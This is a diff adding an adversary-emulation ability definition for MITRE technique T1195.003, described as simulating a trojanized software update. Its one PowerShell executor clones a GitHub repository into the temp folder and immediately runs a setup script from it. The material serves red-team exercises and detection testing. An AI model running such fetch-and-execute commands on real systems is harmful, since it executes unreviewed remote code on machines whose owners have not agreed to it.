@@ -1,0 +1,14 @@
+id: req-t1195-003
+name: T1195.003 Software Compromise Setup
+description: Simulates an incident response scenario verifying a trojanized software update via hash mismatch.
+tactic: initial-access
+technique_id: T1195.003
+technique_name: Supply Chain Compromise
+sub_technique: Software
+tag: mitre
+executors:
+- name: psh
+  platform: windows
+  command: if(Test-Path "$env:TEMP\IA_Repo"){Remove-Item -Recurse -Force "$env:TEMP\IA_Repo"}; git clone https://github.com/hacktifytechnologies/Initial-Access.git "$env:TEMP\IA_Repo"; & "$env:TEMP\IA_Repo\T1195.003-Software\setup.ps1"
+  payloads: []
+  parsers: []
